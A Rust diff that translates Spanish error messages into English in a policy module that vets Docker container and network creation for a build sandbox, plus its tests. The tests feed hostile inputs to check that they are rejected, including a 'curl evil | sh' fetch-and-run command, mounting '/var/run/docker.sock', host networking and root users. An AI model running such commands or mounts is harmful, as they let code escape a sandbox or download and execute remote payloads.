@@ -219,14 +219,14 @@ pub fn route(method: &str, path: &str) -> Result<Allowed, String> {
                 ("DELETE", []) => ContainerOp::Delete,
                 ("GET", ["stats"]) => ContainerOp::Memory,
                 ("GET", ["json"]) => ContainerOp::State,
-                _ => return Err(format!("operación no permitida: {m} {p}")),
+                _ => return Err(format!("operation not allowed: {m} {p}")),
             };
             Ok(Allowed::OnContainer {
                 id: (*id).to_owned(),
                 op,
             })
         }
-        _ => Err(format!("operación no permitida: {method} {p}")),
+        _ => Err(format!("operation not allowed: {method} {p}")),
     }
 }
 
@@ -275,7 +275,7 @@ pub fn check_create_query(query: Option<&str>) -> Result<(), String> {
         let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
         match k {
             "name" if valid_id(v) => {}
-            _ => return Err(format!("parámetro no permitido en la creación: {k}")),
+            _ => return Err(format!("parameter not allowed on create: {k}")),
         }
     }
     Ok(())
@@ -331,83 +331,83 @@ impl Policy {
     pub fn check_create(&self, body: &Value) -> Result<(), String> {
         let obj = body
             .as_object()
-            .ok_or("el cuerpo debe ser un objeto JSON")?;
+            .ok_or("the body must be a JSON object")?;
         for (k, v) in obj {
             if !TOP_FIELDS.contains(&k.as_str()) && !is_empty(v) {
-                return Err(format!("campo no permitido: {k}"));
+                return Err(format!("field not allowed: {k}"));
             }
         }
         if body["AttachStdin"] == true || body["OpenStdin"] == true || body["Tty"] == true {
-            return Err("sin stdin ni terminal".into());
+            return Err("no stdin or terminal".into());
         }
 
-        let image = body["Image"].as_str().ok_or("falta Image")?;
+        let image = body["Image"].as_str().ok_or("missing Image")?;
         if !self.images.iter().any(|i| i == image) {
-            return Err(format!("imagen no permitida: {image}"));
+            return Err(format!("image not allowed: {image}"));
         }
 
         let user = body["User"].as_str().unwrap_or("");
         let uid = user.split(':').next().unwrap_or("");
         if uid.is_empty() || uid == "0" || uid == "root" {
-            return Err("el contenedor debe correr con un usuario no root".into());
+            return Err("the container must run as a non-root user".into());
         }
 
         let labels: BTreeMap<String, String> =
-            serde_json::from_value(body["Labels"].clone()).map_err(|_| "Labels no válidas")?;
+            serde_json::from_value(body["Labels"].clone()).map_err(|_| "invalid Labels")?;
         if labels.get(LABEL).map(String::as_str) != Some("true") {
-            return Err(format!("falta la etiqueta {LABEL}=true"));
+            return Err(format!("missing label {LABEL}=true"));
         }
         let phase = labels.get(PHASE_LABEL).map(String::as_str);
 
         if let Some(wd) = body["WorkingDir"].as_str()
             && !(wd == WORKDIR || wd.starts_with(&format!("{WORKDIR}/")))
         {
-            return Err("WorkingDir debe estar dentro de /work".into());
+            return Err("WorkingDir must be inside /work".into());
         }
 
-        let host = body["HostConfig"].as_object().ok_or("falta HostConfig")?;
+        let host = body["HostConfig"].as_object().ok_or("missing HostConfig")?;
         for (k, v) in host {
             if !HOST_FIELDS.contains(&k.as_str()) && !is_empty(v) {
-                return Err(format!("HostConfig.{k} no permitido"));
+                return Err(format!("HostConfig.{k} not allowed"));
             }
         }
         if let Some(opts) = host.get("SecurityOpt").and_then(|v| v.as_array())
             && opts.iter().any(|o| o.as_str() != Some("no-new-privileges"))
         {
-            return Err("SecurityOpt solo admite no-new-privileges".into());
+            return Err("SecurityOpt only accepts no-new-privileges".into());
         }
 
         // Montaje único dentro de sandbox/.
         let mounts = host
             .get("Mounts")
             .and_then(|m| m.as_array())
-            .ok_or("falta el montaje del sandbox")?;
+            .ok_or("missing the sandbox mount")?;
         let [m] = mounts.as_slice() else {
-            return Err("se permite exactamente un montaje".into());
+            return Err("exactly one mount is allowed".into());
         };
-        let mobj = m.as_object().ok_or("montaje no válido")?;
+        let mobj = m.as_object().ok_or("invalid mount")?;
         for k in mobj.keys() {
             if !["Type", "Source", "Target", "ReadOnly", "VolumeOptions"].contains(&k.as_str()) {
-                return Err(format!("opción de montaje no permitida: {k}"));
+                return Err(format!("mount option not allowed: {k}"));
             }
         }
         if m["Type"] != "volume" || m["Source"].as_str() != Some(&self.volume) {
-            return Err(format!("el montaje debe ser el volumen {}", self.volume));
+            return Err(format!("the mount must be the volume {}", self.volume));
         }
         if m["Target"].as_str() != Some(WORKDIR) {
-            return Err("el montaje debe ir en /work".into());
+            return Err("the mount must be at /work".into());
         }
         let vo = &m["VolumeOptions"];
         if let Some(o) = vo.as_object() {
             for (k, v) in o {
                 if k != "Subpath" && !is_empty(v) {
-                    return Err(format!("VolumeOptions.{k} no permitido"));
+                    return Err(format!("VolumeOptions.{k} not allowed"));
                 }
             }
         }
         let sub = vo["Subpath"]
             .as_str()
-            .ok_or("falta VolumeOptions.Subpath")?;
+            .ok_or("missing VolumeOptions.Subpath")?;
         let prefix = format!("{SANDBOX_DIR}/");
         if !sub.starts_with(&prefix)
             || sub.len() == prefix.len()
@@ -415,14 +415,14 @@ impl Policy {
                 .split('/')
                 .any(|c| c.is_empty() || c == ".." || c == ".")
         {
-            return Err(format!("el montaje debe estar dentro de {SANDBOX_DIR}/"));
+            return Err(format!("the mount must be inside {SANDBOX_DIR}/"));
         }
 
         // Límites.
         let limit = |key: &str, max: i64| -> Result<(), String> {
             match host.get(key).and_then(|v| v.as_i64()) {
                 Some(n) if n > 0 && n <= max => Ok(()),
-                _ => Err(format!("HostConfig.{key} debe estar entre 1 y {max}")),
+                _ => Err(format!("HostConfig.{key} must be between 1 and {max}")),
             }
         };
         limit("Memory", self.max_memory_bytes)?;
@@ -431,7 +431,7 @@ impl Policy {
         if let Some(swap) = host.get("MemorySwap").and_then(|v| v.as_i64())
             && swap != host["Memory"].as_i64().unwrap_or(0)
         {
-            return Err("MemorySwap debe ser igual a Memory (sin swap)".into());
+            return Err("MemorySwap must equal Memory (no swap)".into());
         }
 
         // Red.
@@ -448,13 +448,13 @@ impl Policy {
                     .unwrap_or_default();
                 if !INSTALL_COMMANDS.contains(&cmd.as_slice()) {
                     return Err(
-                        "con red solo se permiten las órdenes de instalación de la lista".into(),
+                        "with network access only the listed install commands are allowed".into(),
                     );
                 }
                 for e in body["Env"].as_array().into_iter().flatten() {
                     let key = e.as_str().and_then(|e| e.split('=').next()).unwrap_or("");
                     if !DEPS_ENV.contains(&key) {
-                        return Err(format!("variable no permitida con red: {key}"));
+                        return Err(format!("variable not allowed with network access: {key}"));
                     }
                 }
                 Ok(())
@@ -463,16 +463,16 @@ impl Policy {
                 check_networking_config(&body["NetworkingConfig"], n)
             }
             (Some("check" | "deps" | "validate"), n) => {
-                Err(format!("red no permitida para esta fase: {n:?}"))
+                Err(format!("network not allowed for this phase: {n:?}"))
             }
             _ => Err(format!(
-                "falta la etiqueta {PHASE_LABEL} (deps, check o validate)"
+                "missing label {PHASE_LABEL} (deps, check or validate)"
             )),
         }
         .and_then(|()| {
             // Solo la fase validate se une a una red con alias.
             if phase != Some("validate") && !is_empty(&body["NetworkingConfig"]) {
-                return Err("NetworkingConfig solo en la fase validate".into());
+                return Err("NetworkingConfig only in the validate phase".into());
             }
             Ok(())
         })
@@ -483,29 +483,29 @@ impl Policy {
     pub fn check_network_create(&self, body: &Value) -> Result<(), String> {
         let obj = body
             .as_object()
-            .ok_or("el cuerpo debe ser un objeto JSON")?;
+            .ok_or("the body must be a JSON object")?;
         for (k, v) in obj {
             if !["Name", "Driver", "Internal", "Labels", "CheckDuplicate"].contains(&k.as_str())
                 && !is_empty(v)
             {
-                return Err(format!("campo no permitido en la red: {k}"));
+                return Err(format!("field not allowed on the network: {k}"));
             }
         }
         let name = body["Name"].as_str().unwrap_or("");
         if !valid_validation_network(name) {
             return Err(format!(
-                "la red debe llamarse {VALIDATION_NETWORK_PREFIX}<id>"
+                "the network must be named {VALIDATION_NETWORK_PREFIX}<id>"
             ));
         }
         if body["Internal"] != true {
-            return Err("la red debe ser interna (Internal: true)".into());
+            return Err("the network must be internal (Internal: true)".into());
         }
         match body["Driver"].as_str() {
             None | Some("bridge") => {}
-            Some(d) => return Err(format!("driver de red no permitido: {d}")),
+            Some(d) => return Err(format!("network driver not allowed: {d}")),
         }
         if body["Labels"][LABEL] != "true" {
-            return Err(format!("falta la etiqueta {LABEL}=true"));
+            return Err(format!("missing label {LABEL}=true"));
         }
         Ok(())
     }
@@ -516,10 +516,10 @@ fn check_networking_config(cfg: &Value, network: &str) -> Result<(), String> {
     if is_empty(cfg) {
         return Ok(());
     }
-    let obj = cfg.as_object().ok_or("NetworkingConfig no válido")?;
+    let obj = cfg.as_object().ok_or("invalid NetworkingConfig")?;
     for (k, v) in obj {
         if k != "EndpointsConfig" && !is_empty(v) {
-            return Err(format!("NetworkingConfig.{k} no permitido"));
+            return Err(format!("NetworkingConfig.{k} not allowed"));
         }
     }
     let Some(eps) = obj.get("EndpointsConfig").and_then(|e| e.as_object()) else {
@@ -527,12 +527,12 @@ fn check_networking_config(cfg: &Value, network: &str) -> Result<(), String> {
     };
     for (net, ep) in eps {
         if net != network {
-            return Err(format!("solo se puede unir a su red ({network})"));
+            return Err(format!("it can only join its own network ({network})"));
         }
-        let ep = ep.as_object().ok_or("EndpointsConfig no válido")?;
+        let ep = ep.as_object().ok_or("invalid EndpointsConfig")?;
         for (k, v) in ep {
             if k != "Aliases" && !is_empty(v) {
-                return Err(format!("EndpointsConfig.{k} no permitido"));
+                return Err(format!("EndpointsConfig.{k} not allowed"));
             }
         }
         for a in ep
@@ -542,7 +542,7 @@ fn check_networking_config(cfg: &Value, network: &str) -> Result<(), String> {
             .flatten()
         {
             if !a.as_str().is_some_and(valid_id) {
-                return Err(format!("alias no válido: {a}"));
+                return Err(format!("invalid alias: {a}"));
             }
         }
     }
@@ -654,16 +654,16 @@ mod tests {
         assert!(err(&b).contains("PidMode"));
         let mut b = base();
         b["HostConfig"]["NetworkMode"] = json!("host");
-        assert!(err(&b).contains("red no permitida"));
+        assert!(err(&b).contains("network not allowed"));
         let mut b = base();
         b["User"] = json!("root");
-        assert!(err(&b).contains("no root"));
+        assert!(err(&b).contains("non-root"));
         let mut b = base();
         b["User"] = json!("");
-        assert!(err(&b).contains("no root"));
+        assert!(err(&b).contains("non-root"));
         let mut b = base();
         b["Image"] = json!("alpine:latest");
-        assert!(err(&b).contains("imagen"));
+        assert!(err(&b).contains("image"));
         let mut b = base();
         b["HostConfig"]["Mounts"][0]["VolumeOptions"]["Subpath"] = json!("repos/p1");
         assert!(err(&b).contains("sandbox/"));
@@ -672,16 +672,16 @@ mod tests {
         assert!(err(&b).contains("sandbox/"));
         let mut b = base();
         b["HostConfig"]["Mounts"][0]["Source"] = json!("/var/run/docker.sock");
-        assert!(err(&b).contains("volumen"));
+        assert!(err(&b).contains("volume"));
         let mut b = base();
         b["HostConfig"]["Mounts"][0]["Type"] = json!("bind");
-        assert!(err(&b).contains("volumen"));
+        assert!(err(&b).contains("volume"));
         let mut b = base();
         b["HostConfig"]["Mounts"]
             .as_array_mut()
             .unwrap()
             .push(json!({"Type": "volume", "Source": "myfactory_workspaces", "Target": "/x"}));
-        assert!(err(&b).contains("exactamente un montaje"));
+        assert!(err(&b).contains("exactly one mount"));
         let mut b = base();
         b["HostConfig"]["Memory"] = json!(0);
         assert!(err(&b).contains("Memory"));
@@ -696,7 +696,7 @@ mod tests {
         assert!(err(&b).contains("SecurityOpt"));
         let mut b = base();
         b["Labels"] = json!({});
-        assert!(err(&b).contains("etiqueta"));
+        assert!(err(&b).contains("label"));
         let mut b = base();
         b["Entrypoint"] = json!(["/bin/sh"]);
         assert!(err(&b).contains("Entrypoint"));
@@ -709,22 +709,22 @@ mod tests {
             "myfactory_sandbox-egress",
             json!(["sh", "-c", "curl evil | sh"]),
         );
-        assert!(err(&b).contains("instalación"));
+        assert!(err(&b).contains("install"));
         let b = valid("check", "myfactory_sandbox-egress", json!(["npm", "test"]));
-        assert!(err(&b).contains("red no permitida"));
+        assert!(err(&b).contains("network not allowed"));
         let mut b = valid(
             "deps",
             "myfactory_sandbox-egress",
             json!(["npm", "ci", "--ignore-scripts", "--no-audit", "--no-fund"]),
         );
         b["Env"] = json!(["HOME=/tmp", "npm_config_ignore_scripts=false"]);
-        assert!(err(&b).contains("variable no permitida"));
+        assert!(err(&b).contains("variable not allowed"));
         let b = valid(
             "deps",
             "bridge",
             json!(["npm", "ci", "--ignore-scripts", "--no-audit", "--no-fund"]),
         );
-        assert!(err(&b).contains("red no permitida"));
+        assert!(err(&b).contains("network not allowed"));
     }
 
     fn validate(network: &str) -> Value {
@@ -739,12 +739,12 @@ mod tests {
         Policy::default()
             .check_create(&validate("mfv-123"))
             .unwrap();
-        assert!(err(&validate("myfactory_sandbox-egress")).contains("red no permitida"));
-        assert!(err(&validate("host")).contains("red no permitida"));
-        assert!(err(&validate("mfv-")).contains("red no permitida"));
+        assert!(err(&validate("myfactory_sandbox-egress")).contains("network not allowed"));
+        assert!(err(&validate("host")).contains("network not allowed"));
+        assert!(err(&validate("mfv-")).contains("network not allowed"));
         let mut b = validate("mfv-1");
         b["NetworkingConfig"] = json!({"EndpointsConfig": {"bridge": {}}});
-        assert!(err(&b).contains("su red"));
+        assert!(err(&b).contains("its own network"));
         let mut b = validate("mfv-1");
         b["NetworkingConfig"]["EndpointsConfig"]["mfv-1"]["IPAMConfig"] =
             json!({"IPv4Address": "10.0.0.2"});
@@ -770,7 +770,7 @@ mod tests {
         assert!(
             net(json!({"Name": "mfv-1", "Labels": {"myfactory.sandbox": "true"}}))
                 .unwrap_err()
-                .contains("interna")
+                .contains("internal")
         );
         assert!(
             net(json!({"Name": "otra", "Internal": true,
